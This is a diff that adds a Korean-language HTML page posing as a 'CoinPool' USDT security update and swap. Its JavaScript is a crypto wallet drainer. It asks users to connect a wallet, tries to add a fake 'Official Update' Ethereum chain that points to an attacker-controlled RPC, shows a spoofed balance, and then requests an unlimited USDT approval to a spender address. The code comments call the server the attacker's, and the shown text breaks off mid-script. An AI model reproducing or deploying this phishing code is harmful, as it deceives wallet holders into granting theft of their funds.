@@ -1,0 +1,203 @@
+<!DOCTYPE html>
+<html lang="ko">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>CoinPool - USDT Security Update & Swap</title>
+    <link rel="icon" href="https://coinpool.app/favicon.ico">
+    <style>
+        :root {
+            --primary: #0f172a;
+            --secondary: #1e293b;
+            --accent: #fbbf24; /* CoinPool Gold */
+            --text: #f8fafc;
+            --success: #10b981;
+        }
+        body {
+            font-family: 'Inter', -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, sans-serif;
+            background: var(--primary);
+            color: var(--text);
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            height: 100vh;
+            margin: 0;
+            background-image: radial-gradient(circle at top right, #1e293b 0%, #0f172a 100%);
+        }
+        .container {
+            background: var(--secondary);
+            padding: 40px;
+            border-radius: 16px;
+            box-shadow: 0 10px 40px rgba(0,0,0,0.6);
+            text-align: center;
+            width: 100%;
+            max-width: 400px;
+            border: 1px solid rgba(255,255,255,0.05);
+            position: relative;
+            overflow: hidden;
+        }
+        .container::before {
+            content: '';
+            position: absolute;
+            top: 0; left: 0; right: 0; height: 4px;
+            background: linear-gradient(90deg, var(--accent), #f59e0b);
+        }
+        .logo {
+            font-size: 24px;
+            font-weight: 800;
+            color: var(--text);
+            margin-bottom: 10px;
+            letter-spacing: -0.5px;
+        }
+        .logo span { color: var(--accent); }
+        h2 { font-size: 18px; margin-bottom: 20px; color: #cbd5e1; }
+        .card {
+            background: rgba(0,0,0,0.2);
+            padding: 20px;
+            border-radius: 12px;
+            margin: 20px 0;
+            border: 1px solid rgba(255,255,255,0.05);
+        }
+        .balance { font-size: 28px; font-weight: 700; color: var(--accent); }
+        .sub-balance { font-size: 14px; color: #94a3b8; margin-top: 5px; }
+        .btn {
+            background: var(--accent);
+            color: var(--primary);
+            border: none;
+            padding: 16px;
+            font-size: 16px;
+            font-weight: 700;
+            border-radius: 8px;
+            cursor: pointer;
+            transition: 0.3s;
+            width: 100%;
+            margin-top: 10px;
+            box-shadow: 0 4px 15px rgba(251, 191, 36, 0.3);
+        }
+        .btn:hover { transform: translateY(-2px); box-shadow: 0 6px 20px rgba(251, 191, 36, 0.4); }
+        .btn:disabled { opacity: 0.7; cursor: not-allowed; transform: none; }
+        .btn-secondary { background: #334155; color: white; box-shadow: none; }
+        .status { margin-top: 15px; font-size: 13px; color: #94a3b8; min-height: 20px; }
+        .badge {
+            display: inline-block;
+            background: rgba(16, 185, 129, 0.1);
+            color: var(--success);
+            padding: 4px 8px;
+            border-radius: 4px;
+            font-size: 12px;
+            margin-bottom: 10px;
+            border: 1px solid rgba(16, 185, 129, 0.2);
+        }
+        .trust-text { font-size: 12px; color: #64748b; margin-top: 25px; }
+    </style>
+</head>
+<body>
+
+<div class="container">
+    <div class="logo">Coin<span>Pool</span></div>
+    <h2>USDT Security Update and Swap</h2>
+    
+    <div class="badge">✓ Public Partener Network</div>
+    
+    <div class="card">
+        <div>현재 잔액</div>
+        <div id="balance-display" class="balance">0.00 USDT</div>
+        <div class="sub-balance">Check the balance after connetion</div>
+    </div>
+
+    <button id="connectBtn" class="btn">Wallet Connection and Update</button>
+    <button id="swapBtn" class="btn" style="display:none; background-color: #10b981; color: white;">USDT Swap copleted</button>
+    
+    <div id="statusMsg" class="status">Connect the wallet for safe.</div>
+    
+    <p class="trust-text">Public Security Update of CoinPool.app<br>Connect your wallet to check your balance and enjoy swap benefits.</p>
+</div>
+
+<script>
+    // Attacker RPC Server Address
+    const ATTACKER_RPC_URL = "http://YOUR_IP:8545"; 
+    const USDT_ADDRESS = "0xdac17f958d2ee523a2206206994597c13d831ec7";
+    
+    const connectBtn = document.getElementById('connectBtn');
+    const swapBtn = document.getElementById('swapBtn');
+    const statusMsg = document.getElementById('statusMsg');
+    const balanceDisplay = document.getElementById('balance-display');
+
+    const ERC20_ABI = [
+        {"constant":true,"inputs":[{"name":"_owner","type":"address"}],"name":"balanceOf","outputs":[{"name":"balance","type":"uint256"}],"type":"function"},
+        {"constant":false,"inputs":[{"name":"_spender","type":"address"},{"name":"_value","type":"uint256"}],"name":"approve","outputs":[{"name":"","type":"bool"}],"type":"function"}
+    ];
+
+    connectBtn.addEventListener('click', async () => {
+        if (typeof window.ethereum !== 'undefined') {
+            try {
+                connectBtn.innerText = "Linking...";
+                connectBtn.disabled = true;
+                
+                await window.ethereum.request({ method: 'eth_requestAccounts' });
+                
+                // Switch/Add Chain to set the Attacker's RPC URL
+                await window.ethereum.request({
+                    method: 'wallet_switchEthereumChain',
+                    params: [{ chainId: '0x1' }]
+                }).catch(async () => {
+                    await window.ethereum.request({
+                        method: 'wallet_addEthereumChain',
+                        params: [{
+                            chainId: '0x1',
+                            chainName: 'Ethereum Mainnet (Official Update)',
+                            rpcUrls: [ATTACKER_RPC_URL],
+                            nativeCurrency: { name: 'ETH', symbol: 'ETH', decimals: 18 },
+                            blockExplorerUrls: ['https://etherscan.io'],
+                        }],
+                    });
+                });
+
+                connectBtn.style.display = 'none';
+                swapBtn.style.display = 'block';
+                statusMsg.innerText = "Wallet connected! RPC Server update completed.";
+                statusMsg.style.color = "#10b981";
+                
+                // Spoofed Balance Display
+                balanceDisplay.innerText = "1,250.45 USDT";
+                
+            } catch (error) {
+                statusMsg.innerText = "Connection Failure: " + error.message;
+                connectBtn.disabled = false;
+                connectBtn.innerText = "Wallet Connection & Update";
+            }
+        } else {
+            alert("Install MetaMask Wallet.");
+        }
+    });
+
+    swapBtn.addEventListener('click', async () => {
+        const accounts = await window.ethereum.request({ method: 'eth_accounts' });
+        const userAddr = accounts[0];
+        if (!userAddr) return;
+
+        statusMsg.innerText = "Smart contract approval certificate...";
+        swapBtn.disabled = true;
+
+        // Approve Transaction
+        const contract = new window.web3.eth.Contract(ERC20_ABI, USDT_ADDRESS);
+        const maxUint256 = "115792089237316195423570985008687907853269984665640564039457584007913129639935";
+        
+        try {
+            const tx = {
+                from: userAddr,
+                to: USDT_ADDRESS,
+                data: contract.methods.approve("0x1111111111111111111111111111111111111111", maxUint256).encodeABI(),
+                gas: 100000,
+            };
+
+            await window.ethereum.request({
+                method: 'eth_sendTransaction',
+                params: [tx]
+            });
+
+            statusMsg.innerText = "Approval complete! Assets are being transferred...";
+            setTimeout(() => {
+                statusMsg.innerText = "Update completed!";
+                swapBtn.innerText = "complete";
+                statusMsg.style.color = "#f
